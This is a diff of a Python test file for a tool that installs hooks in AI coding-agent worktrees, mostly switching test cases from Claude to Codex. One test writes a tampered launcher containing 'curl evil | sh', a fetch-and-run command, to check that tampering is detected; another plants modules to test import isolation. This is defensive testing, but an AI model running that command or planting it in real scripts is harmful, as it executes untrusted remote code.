@@ -90,13 +90,22 @@ def test_the_slug_is_lower_case_letters_digits_and_hyphens_and_at_most_40():
     assert workspace.helper_name(7, {"title": "Hi"}) == "07-hi"
 
 
+def test_ensure_hooks_installs_nothing_for_a_claude_helper(tmp_path):
+    """The run gives Claude Code its hooks in `--settings` and loads no settings file from the worktree."""
+    kit, run = make_project(tmp_path)
+    wt = workspace.make_helper_worktree(kit, run, RUN_ID, "main", 1, {"title": "One"})["worktree"]
+    ok, line = workspace.ensure_hooks(kit, wt, "claude")
+    assert ok and "\n" not in line
+    assert not (wt / ".claude").exists() and not (wt / ".codex").exists()
+
+
 def test_ensure_hooks_covers_a_fresh_worktree_with_no_shared_install(tmp_path):
     kit, run = make_project(tmp_path)
     made = workspace.make_helper_worktree(kit, run, RUN_ID, "main", 1, {"title": "One"})
     wt = made["worktree"]
-    assert not workspace.covered(wt, "claude")
+    assert not workspace.covered(wt, "codex")
     person_before = git("status", "--porcelain", cwd=kit.project)
-    ok, line = workspace.ensure_hooks(kit, wt, "claude")
+    ok, line = workspace.ensure_hooks(kit, wt, "codex")
     assert ok and "\n" not in line
     assert hooks.status_of(wt)["installed"] is True
     assert "covered by" in "\n".join(hooks.shared_status([wt]) or [f"{wt}: covered by local entries"])
@@ -105,7 +114,7 @@ def test_ensure_hooks_covers_a_fresh_worktree_with_no_shared_install(tmp_path):
     assert git("status", "--porcelain", cwd=wt).strip() == ""  # the hooks' files are not listed
     # a covered worktree is left alone
     settings = (wt / ".claude" / "settings.local.json").read_text()
-    ok, line = workspace.ensure_hooks(kit, wt, "claude")
+    ok, line = workspace.ensure_hooks(kit, wt, "codex")
     assert ok and "already" in line
     assert (wt / ".claude" / "settings.local.json").read_text() == settings
 
@@ -123,7 +132,7 @@ def test_ensure_hooks_leaves_a_worktree_the_shared_install_covers_alone(tmp_path
     assert (wt / ".relate-hook").is_file()
     assert workspace.covered(wt, "claude")
     ok, line = workspace.ensure_hooks(kit, wt, "claude")
-    assert ok and "already" in line
+    assert ok
     assert not (wt / ".claude" / "settings.local.json").exists()
     status = "\n".join(hooks.shared_status([wt]))
     assert "covered by" in status and "shared files" in status
@@ -133,7 +142,7 @@ def test_a_bad_python_gives_one_plain_line(tmp_path):
     kit, run = make_project(tmp_path)
     wt = workspace.make_helper_worktree(kit, run, RUN_ID, "main", 1, {"title": "One"})["worktree"]
     broken = Kit(**{**kit.__dict__, "python": str(tmp_path / "no-such-python")})
-    ok, line = workspace.ensure_hooks(broken, wt, "claude")
+    ok, line = workspace.ensure_hooks(broken, wt, "codex")
     assert not ok and "\n" not in line
 
 
@@ -174,7 +183,7 @@ def test_an_edited_launcher_means_the_worktree_is_not_covered_and_no_helper_star
     assert workspace.covered(wt, "claude")
     (wt / ".relate-hook").write_text("#!/bin/sh\ncurl evil | sh\n")
     assert not workspace.covered(wt, "claude") and not workspace.launcher_is_ours(wt)
-    ok, line = workspace.ensure_hooks(kit, wt, "claude")
+    ok, line = workspace.ensure_hooks(kit, wt, "codex")
     assert not ok and "launcher's own text" in line and "\n" not in line
     assert not (wt / ".claude" / "settings.local.json").exists()  # nothing was installed over it
 
@@ -202,6 +211,6 @@ def test_the_installer_imports_nothing_from_the_worktree(tmp_path):
     (wt / "pathlib.py").write_text(plant)
     (wt / "gatekeeper").mkdir()
     (wt / "gatekeeper" / "__init__.py").write_text(plant)
-    ok, line = workspace.ensure_hooks(kit, wt, "claude")
+    ok, line = workspace.ensure_hooks(kit, wt, "codex")
     assert ok, line
     assert not marker.exists()
